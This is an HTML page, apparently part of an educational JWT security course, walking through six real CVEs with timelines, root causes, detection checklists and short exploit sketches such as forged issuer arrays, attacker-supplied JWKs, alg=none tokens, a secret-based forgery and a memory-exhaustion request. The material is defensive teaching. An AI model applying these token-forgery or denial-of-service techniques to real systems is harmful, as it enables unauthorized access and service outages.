@@ -1,0 +1,330 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>JWT Security Mastery — CVE Deep-Dives</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@300;400;500;700&family=Space+Grotesk:wght@400;500;700&display=swap');
+*{margin:0;padding:0;box-sizing:border-box}
+:root{--bg:#0a0e17;--bg2:#111827;--bg3:#1a2236;--surface:#1e293b;--border:#2d3a52;--text:#e2e8f0;--text2:#94a3b8;--text3:#64748b;--accent:#00e5a0;--accent2:#00c9ff;--red:#ff4d6a;--orange:#ff9f43;--yellow:#ffd93d;--purple:#a78bfa;--mono:'JetBrains Mono',monospace;--sans:'Space Grotesk',sans-serif}
+body{background:var(--bg);color:var(--text);font-family:var(--sans);line-height:1.6;min-height:100vh;overflow-x:hidden}
+.progress-wrap{position:fixed;top:0;left:0;width:100%;height:3px;background:var(--bg2);z-index:1000}
+.progress-bar{height:100%;background:linear-gradient(90deg,var(--accent),var(--accent2));width:75%}
+.topnav{position:fixed;top:3px;left:0;width:100%;background:rgba(10,14,23,.92);backdrop-filter:blur(12px);border-bottom:1px solid var(--border);z-index:999;display:flex;align-items:center;justify-content:space-between;padding:.6rem 1.5rem;font-family:var(--mono);font-size:.82rem}
+.topnav a{color:var(--accent);text-decoration:none}.topnav a:hover{color:var(--accent2)}
+.topnav .page-ind{color:var(--text2)}
+.hamburger{background:none;border:none;color:var(--text);font-size:1.2rem;cursor:pointer;padding:4px 8px}
+.sidebar{position:fixed;top:52px;left:0;width:230px;height:calc(100vh - 52px);background:var(--bg2);border-right:1px solid var(--border);padding:1.2rem .8rem;overflow-y:auto;z-index:998;transform:translateX(-100%);transition:transform .3s}
+.sidebar.open{transform:translateX(0)}
+.sidebar a{display:block;color:var(--text2);text-decoration:none;font-size:.78rem;padding:.45rem .6rem;border-radius:6px;margin-bottom:2px;transition:all .2s;font-family:var(--mono)}
+.sidebar a:hover,.sidebar a.active{background:var(--bg3);color:var(--accent)}
+.sidebar a.active{border-left:2px solid var(--accent)}
+.main{margin-top:52px;padding:2.5rem 2rem;max-width:960px;margin-left:auto;margin-right:auto}
+@media(min-width:1100px){.sidebar{transform:translateX(0)}.main{margin-left:230px;max-width:820px}}
+.section-title{font-size:1.3rem;font-weight:700;margin:2.5rem 0 1rem;position:relative;padding-left:1rem}
+.section-title::before{content:'';position:absolute;left:0;top:4px;bottom:4px;width:3px;background:var(--accent);border-radius:2px}
+.page-header{font-size:1.8rem;font-weight:700;margin-bottom:.4rem}
+.page-sub{color:var(--text2);font-size:.92rem;margin-bottom:2rem}
+
+/* CVE Cards */
+.cve-grid{display:grid;grid-template-columns:1fr 1fr;gap:1rem;margin:1.5rem 0}
+@media(max-width:700px){.cve-grid{grid-template-columns:1fr}}
+.cve-card{background:var(--surface);border:1px solid var(--border);border-radius:12px;padding:1.4rem;cursor:pointer;transition:all .3s;position:relative;overflow:hidden}
+.cve-card:hover{border-color:var(--accent);transform:translateY(-3px);box-shadow:0 8px 24px rgba(0,0,0,.3)}
+.cve-card::before{content:'';position:absolute;top:0;left:0;width:100%;height:3px}
+.cve-card.critical::before{background:var(--red)}
+.cve-card.high::before{background:var(--orange)}
+.cve-card.dos::before{background:var(--yellow)}
+.cve-id{font-family:var(--mono);font-size:.75rem;color:var(--accent2);margin-bottom:.3rem}
+.cve-title{font-size:.95rem;font-weight:600;margin-bottom:.4rem}
+.cve-meta{display:flex;gap:.5rem;flex-wrap:wrap;margin-bottom:.6rem}
+.cve-tag{font-size:.65rem;padding:2px 8px;border-radius:4px;font-family:var(--mono)}
+.cve-tag.sev-crit{background:rgba(255,77,106,.15);color:var(--red)}
+.cve-tag.sev-high{background:rgba(255,159,67,.15);color:var(--orange)}
+.cve-tag.sev-dos{background:rgba(255,217,61,.15);color:var(--yellow)}
+.cve-tag.lib{background:rgba(0,201,255,.1);color:var(--accent2)}
+.cve-desc{font-size:.78rem;color:var(--text2);line-height:1.5}
+.click-hint{font-size:.7rem;color:var(--text3);margin-top:.6rem;font-family:var(--mono)}
+
+/* Modal */
+.modal-overlay{position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,.7);backdrop-filter:blur(4px);z-index:2000;display:none;justify-content:center;align-items:flex-start;padding:2rem;overflow-y:auto}
+.modal-overlay.show{display:flex}
+.modal{background:var(--bg2);border:1px solid var(--border);border-radius:16px;max-width:740px;width:100%;padding:2rem;position:relative;animation:modalIn .3s ease}
+@keyframes modalIn{from{opacity:0;transform:translateY(20px)}to{opacity:1;transform:translateY(0)}}
+.modal-close{position:absolute;top:1rem;right:1rem;background:none;border:1px solid var(--border);color:var(--text2);width:32px;height:32px;border-radius:8px;cursor:pointer;font-size:1rem;display:flex;align-items:center;justify-content:center;transition:all .2s}
+.modal-close:hover{border-color:var(--red);color:var(--red)}
+.modal h2{font-size:1.3rem;margin-bottom:.3rem}
+.modal .modal-id{font-family:var(--mono);font-size:.82rem;color:var(--accent2);margin-bottom:1rem}
+
+.modal-section{margin:1.5rem 0}
+.modal-section h3{font-size:.88rem;font-family:var(--mono);color:var(--accent);margin-bottom:.6rem;padding-bottom:.4rem;border-bottom:1px solid var(--border)}
+.modal-section p{font-size:.85rem;color:var(--text2);margin-bottom:.5rem}
+.modal .code-block{background:var(--bg);border:1px solid var(--border);border-radius:8px;padding:.8rem;font-family:var(--mono);font-size:.72rem;color:var(--text2);margin:.6rem 0;overflow-x:auto;white-space:pre;line-height:1.6}
+.code-block .hl{color:var(--red)}.code-block .hl-g{color:var(--accent)}
+
+.checklist{list-style:none;padding:0}
+.checklist li{font-size:.82rem;color:var(--text2);padding:.4rem 0 .4rem 1.4rem;position:relative}
+.checklist li::before{content:'□';position:absolute;left:0;color:var(--accent);font-family:var(--mono)}
+
+.timeline{border-left:2px solid var(--border);padding-left:1.2rem;margin:.8rem 0}
+.timeline-item{position:relative;margin-bottom:1rem}
+.timeline-item::before{content:'';position:absolute;left:-1.45rem;top:.4rem;width:10px;height:10px;border-radius:50%;background:var(--accent);border:2px solid var(--bg2)}
+.timeline-date{font-family:var(--mono);font-size:.72rem;color:var(--accent2)}
+.timeline-text{font-size:.82rem;color:var(--text2)}
+
+.nav-bottom{display:flex;justify-content:space-between;margin-top:3rem;padding-top:1.5rem;border-top:1px solid var(--border)}
+.nav-bottom a{color:var(--accent);text-decoration:none;font-family:var(--mono);font-size:.85rem}
+</style>
+</head>
+<body>
+<div class="progress-wrap"><div class="progress-bar"></div></div>
+<nav class="topnav">
+  <button class="hamburger" onclick="document.querySelector('.sidebar').classList.toggle('open')">&#9776;</button>
+  <a href="page5.html">&larr; Prev</a>
+  <span class="page-ind">6 / 8</span>
+  <a href="page7.html">Next &rarr;</a>
+</nav>
+<aside class="sidebar">
+  <a href="index.html">1. Welcome &amp; Big Picture</a>
+  <a href="page2.html">2. Core Concepts A</a>
+  <a href="page3.html">3. Core Concepts B</a>
+  <a href="page4.html">4. Request/Response Lab</a>
+  <a href="page5.html">5. Advanced Edge Cases</a>
+  <a href="page6.html" class="active">6. CVE Deep-Dives</a>
+  <a href="page7.html">7. Mastery MCQ Challenge</a>
+  <a href="page8.html">8. Summary &amp; Cert</a>
+</aside>
+<main class="main">
+  <h1 class="page-header">CVE Deep-Dives</h1>
+  <p class="page-sub">Real vulnerabilities as interactive case studies. Click any card to see the full story: timeline, exploit, root cause, and how you'd spot it.</p>
+
+  <div class="cve-grid">
+    <div class="cve-card critical" onclick="openModal(0)">
+      <div class="cve-id">CVE-2025-30144</div>
+      <div class="cve-title">Fast-JWT Issuer Array Bypass</div>
+      <div class="cve-meta"><span class="cve-tag sev-crit">CRITICAL</span><span class="cve-tag lib">Node.js fast-jwt</span></div>
+      <div class="cve-desc">Issuer field accepted as array, allowing attacker to include both legitimate and malicious issuers. Enables SSO hijacking.</div>
+      <div class="click-hint">Click to explore →</div>
+    </div>
+
+    <div class="cve-card critical" onclick="openModal(1)">
+      <div class="cve-id">CVE-2025-24976</div>
+      <div class="cve-title">Docker Registry JWK Verification Bypass</div>
+      <div class="cve-meta"><span class="cve-tag sev-crit">CRITICAL</span><span class="cve-tag lib">Distribution Registry</span></div>
+      <div class="cve-desc">Checked kid against trusted list but used key material from token header. Supply chain attack vector.</div>
+      <div class="click-hint">Click to explore →</div>
+    </div>
+
+    <div class="cve-card high" onclick="openModal(2)">
+      <div class="cve-id">CVE-2025-27144</div>
+      <div class="cve-title">Go JOSE Memory Exhaustion</div>
+      <div class="cve-meta"><span class="cve-tag sev-dos">DoS</span><span class="cve-tag lib">Go go-jose</span></div>
+      <div class="cve-desc">Malformed JWTs with thousands of periods caused memory exhaustion. Single request takes down the service.</div>
+      <div class="click-hint">Click to explore →</div>
+    </div>
+
+    <div class="cve-card critical" onclick="openModal(3)">
+      <div class="cve-id">CVE-2025-7079</div>
+      <div class="cve-title">Bluebell-Plus Hard-Coded JWT Key</div>
+      <div class="cve-meta"><span class="cve-tag sev-crit">CRITICAL</span><span class="cve-tag lib">Go forum app</span></div>
+      <div class="cve-desc">JWT signing key hard-coded as "bluebell-plus" in source. Complete authentication bypass for any user.</div>
+      <div class="click-hint">Click to explore →</div>
+    </div>
+
+    <div class="cve-card critical" onclick="openModal(4)">
+      <div class="cve-id">CVE-2024-48916</div>
+      <div class="cve-title">Ceph RadosGW alg=none Bypass</div>
+      <div class="cve-meta"><span class="cve-tag sev-crit">CRITICAL</span><span class="cve-tag lib">Ceph Storage</span></div>
+      <div class="cve-desc">OIDC provider accepted alg=none tokens, allowing full access to Ceph object storage clusters.</div>
+      <div class="click-hint">Click to explore →</div>
+    </div>
+
+    <div class="cve-card high" onclick="openModal(5)">
+      <div class="cve-id">CVE-2023-35348</div>
+      <div class="cve-title">Microsoft AD FS JWT Replay</div>
+      <div class="cve-meta"><span class="cve-tag sev-high">HIGH</span><span class="cve-tag lib">AD FS</span></div>
+      <div class="cve-desc">Missing nonce validation allowed token replay attacks in Active Directory Federation Services.</div>
+      <div class="click-hint">Click to explore →</div>
+    </div>
+  </div>
+
+  <div class="nav-bottom">
+    <a href="page5.html">&larr; Advanced Edge Cases</a>
+    <a href="page7.html">Mastery MCQ Challenge &rarr;</a>
+  </div>
+</main>
+
+<!-- Modal -->
+<div class="modal-overlay" id="modalOverlay" onclick="if(event.target===this)closeModal()">
+  <div class="modal" id="modalContent"></div>
+</div>
+
+<script>
+const cves=[
+  {id:'CVE-2025-30144',title:'Fast-JWT Issuer Array Bypass',
+   timeline:[{date:'Jan 2025',text:'Vulnerability discovered in fast-jwt Node.js library'},{date:'Jan 2025',text:'Advisory published — all versions prior to patch affected'},{date:'Feb 2025',text:'Patch released enforcing string-only issuer validation'}],
+   exploit:`// Malicious token payload
+{
+  "iss": [
+    "https://attacker-controlled.com",  // ← used downstream
+    "https://valid-issuer.company.com"   // ← passes validation
+  ],
+  "sub": "victim_user",
+  "role": "admin",
+  "exp": 9999999999
+}
+
+// Vulnerable validation code
+function validateIssuer(token) {
+  const { iss } = token.payload;
+  // Checks if array CONTAINS trusted issuer → TRUE
+  if (Array.isArray(iss)) {
+    return iss.some(i => allowedIssuers.includes(i));
+  }
+}
+
+// Downstream code uses first element
+const issuerUrl = Array.isArray(iss) ? iss[0] : iss;
+// → "https://attacker-controlled.com"`,
+   rootCause:'The library used Array.includes() to check if the issuer array contained a trusted value, but downstream code extracted the first array element for OIDC resolution. RFC 7519 specifies iss as StringOrURI (not array), but JavaScript\'s loose typing accepted arrays silently.',
+   impact:'Multi-tenant application bypass, SSO hijacking, identity provider confusion. Attacker could impersonate any user by controlling the first issuer in the array.',
+   detection:['Check if your application uses fast-jwt < patched version','Test by sending iss as an array in token payloads','Verify issuer validation rejects non-string values','Review downstream code that reads the iss claim','Monitor for tokens with unexpected issuer formats']},
+
+  {id:'CVE-2025-24976',title:'Docker Distribution Registry JWK Verification Bypass',
+   timeline:[{date:'Mar 2025',text:'Vulnerability reported in Docker Distribution Registry'},{date:'Mar 2025',text:'Analysis reveals kid-to-key mapping flaw'},{date:'Apr 2025',text:'Patch released requiring full key material verification'}],
+   exploit:`// Attacker generates own RSA key pair
+attacker_key = jwk.JWK.generate(kty='RSA', size=2048)
+
+// Uses a VALID kid from trusted list
+header = {
+  "alg": "RS256",
+  "kid": "trusted-key-id-2024",   // ← valid kid
+  "jwk": attacker_key.export()    // ← ATTACKER's key!
+}
+
+payload = {
+  "sub": "admin",
+  "repository": "*",
+  "access": "push,pull"
+}
+
+// Signs with attacker's private key
+// Server checks: kid in trusted list? YES ✓
+// Server uses: key from token header (attacker's!) ✗`,
+   rootCause:'The verification logic checked if the Key ID (kid) existed in the trusted key list, but then used the key material from the token header (jwk) instead of looking up the actual trusted key. This is a TOCTOU (time-of-check/time-of-use) flaw — checking identity in one place but using data from another.',
+   impact:'Unauthorized container registry access. Attacker could push malicious container images to any repository, enabling supply chain attacks on downstream consumers.',
+   detection:['Check if your registry uses Distribution < patched version','Test by sending tokens with valid kid but your own jwk','Verify the server fetches keys from its OWN store, not from token headers','Audit key verification flow for TOCTOU vulnerabilities','Monitor for push operations from unexpected identities']},
+
+  {id:'CVE-2025-27144',title:'Go JOSE Memory Exhaustion',
+   timeline:[{date:'Feb 2025',text:'DoS vulnerability discovered in go-jose'},{date:'Feb 2025',text:'PoC demonstrates single-request service crash'},{date:'Mar 2025',text:'Patch adds structural validation before parsing'}],
+   exploit:`# Generate DoS token
+header = base64_encode('{"alg":"HS256"}')
+payload = base64_encode('{"sub":"test"}')
+
+# Add 10,000 periods
+malicious = f"{header}.{payload}{'.' * 10000}"
+
+# Send to target
+curl -H "Authorization: Bearer {malicious}" target-api.com
+
+# Vulnerable Go code:
+parts := strings.Split(token, ".")
+// Each period creates a new allocation
+// 10,000 dots → 10,000+ string allocations
+// Memory grows exponentially → OOM crash`,
+   rootCause:'The JWT parser called strings.Split() on the raw token without first validating the structure. A valid JWT must have exactly 2 dots (3 parts). The parser allocated memory for every split segment before checking validity.',
+   impact:'Denial of Service — a single malformed request can exhaust server memory and crash the application. No authentication needed to exploit.',
+   detection:['Check if your Go services use go-jose < patched version','Test by sending tokens with excessive periods','Verify parser validates dot count (must be exactly 2) before splitting','Monitor for abnormal memory usage on auth endpoints','Add request size limits at the gateway level (4KB is reasonable for JWTs)']},
+
+  {id:'CVE-2025-7079',title:'Bluebell-Plus Hard-Coded JWT Key',
+   timeline:[{date:'Jan 2025',text:'Hard-coded secret discovered in open-source forum'},{date:'Jan 2025',text:'Secret "bluebell-plus" found in jwt.go source file'},{date:'Feb 2025',text:'Advisory published, all deployments vulnerable'}],
+   exploit:`// Found in jwt.go (the actual source code):
+const (
+    jwtSecret = "bluebell-plus"  // Hard-coded!
+)
+
+// Exploitation:
+import jwt
+SECRET = "bluebell-plus"
+
+payload = {
+    "user_id": 1,         // Admin user ID
+    "exp": future_timestamp
+}
+
+forged = jwt.encode(payload, SECRET, algorithm='HS256')
+// → Valid admin token for ANY bluebell-plus instance`,
+   rootCause:'The developer hard-coded the JWT signing secret as a constant string in the source code. Since the application is open-source, anyone can read the secret and forge tokens. Even in closed-source apps, secrets can be extracted via decompilation or reverse engineering.',
+   impact:'Complete authentication bypass. Any attacker can forge tokens for any user, including admin accounts. Affects every deployment of the application since they all share the same secret.',
+   detection:['grep -r "jwt" src/ to find signing code','Check for const/var declarations near signing functions','Search for common patterns: JWT_SECRET =, jwtSecret =','Verify secrets come from environment variables or secret managers','Run static analysis tools that flag hard-coded credentials']},
+
+  {id:'CVE-2024-48916',title:'Ceph RadosGW OIDC alg=none Bypass',
+   timeline:[{date:'Dec 2024',text:'Vulnerability discovered in Ceph RadosGW OIDC provider'},{date:'Jan 2025',text:'Exploitation details published'},{date:'Feb 2025',text:'Patch removes "none" from accepted algorithms'}],
+   exploit:`# Craft unsigned token for Ceph access
+header = {"alg": "none", "typ": "JWT"}
+payload = {
+  "sub": "admin",
+  "aud": "ceph-radosgw",
+  "iss": "trusted-oidc-provider",
+  "tenant": "admin-tenant",
+  "roles": ["admin", "read-write"],
+  "exp": 9999999999
+}
+
+# Encode without signature (trailing dot, no sig)
+token = f"{b64(header)}.{b64(payload)}."
+
+# Access ALL Ceph object storage
+# List buckets, read/write any object, exfiltrate data`,
+   rootCause:'The RadosGW OIDC verification code included "none" in its list of accepted algorithms. When a token with alg=none was received, it was accepted without any signature verification, trusting all claims from the payload.',
+   impact:'Complete object storage infrastructure compromise. Attacker gains read/write access to all Ceph storage buckets. Potential for data exfiltration, ransomware (encrypting stored objects), and complete data destruction.',
+   detection:['Check Ceph RadosGW version against advisory','Test by sending alg:none tokens to the OIDC endpoint','Verify algorithm whitelist explicitly excludes "none"','Monitor for unsigned tokens in access logs','Audit OIDC configuration for algorithm restrictions']},
+
+  {id:'CVE-2023-35348',title:'Microsoft AD FS JWT Replay Attack',
+   timeline:[{date:'Jul 2023',text:'Replay vulnerability discovered in AD FS'},{date:'Jul 2023',text:'Microsoft issues advisory and patch'},{date:'2023-2025',text:'Gradual rollout of EnforceNonceInJWT setting'}],
+   exploit:`# 1. Intercept legitimate JWT (MITM, XSS, logs)
+intercepted = "eyJhbGciOiJSUzI1Ni..."
+
+# 2. Replay the token indefinitely before expiration
+for i in range(100):
+    response = requests.get(
+        "https://adfs.company.com/protected",
+        headers={"Authorization": f"Bearer {intercepted}"}
+    )
+    print(f"Attempt {i}: {response.status_code}")  # 200 every time!
+
+# No nonce → same token accepted unlimited times
+# No jti tracking → can't detect or block replays`,
+   rootCause:'AD FS did not require or validate a nonce (number-used-once) in JWT assertions. Without nonce validation, any intercepted token could be replayed unlimited times within its validity window. This is a fundamental missing security control.',
+   impact:'Account impersonation. If an attacker captures a valid AD FS token (through network sniffing, XSS, log exposure, or any other means), they can access the victim\'s resources repeatedly until the token expires.',
+   detection:['Run: Get-AdfsProperties | Select EnforceNonceInJWT','If "None" or "Disabled" → VULNERABLE','Enable EnforceNonceInJWT = "Enabled"','Monitor for same token used from different IPs/user-agents','Implement token binding at the application level']}
+];
+
+function openModal(idx){
+  const c=cves[idx];
+  const modal=document.getElementById('modalContent');
+  let checklistHtml=c.detection.map(d=>`<li>${d}</li>`).join('');
+  let timelineHtml=c.timeline.map(t=>`<div class="timeline-item"><div class="timeline-date">${t.date}</div><div class="timeline-text">${t.text}</div></div>`).join('');
+  modal.innerHTML=`
+    <button class="modal-close" onclick="closeModal()">✕</button>
+    <h2>${c.title}</h2>
+    <div class="modal-id">${c.id}</div>
+    <div class="modal-section"><h3>Timeline</h3><div class="timeline">${timelineHtml}</div></div>
+    <div class="modal-section"><h3>Exploit Code / Request</h3><div class="code-block">${escHtml(c.exploit)}</div></div>
+    <div class="modal-section"><h3>Root Cause</h3><p>${c.rootCause}</p></div>
+    <div class="modal-section"><h3>Impact</h3><p>${c.impact}</p></div>
+    <div class="modal-section"><h3>How You Would Spot It</h3><ul class="checklist">${checklistHtml}</ul></div>
+  `;
+  document.getElementById('modalOverlay').classList.add('show');
+  document.body.style.overflow='hidden';
+}
+function closeModal(){
+  document.getElementById('modalOverlay').classList.remove('show');
+  document.body.style.overflow='';
+}
+function escHtml(s){return s.replace(/</g,'&lt;').replace(/>/g,'&gt;')}
+document.addEventListener('keydown',e=>{if(e.key==='Escape')closeModal()});
+</script>
+</body>
+</html>
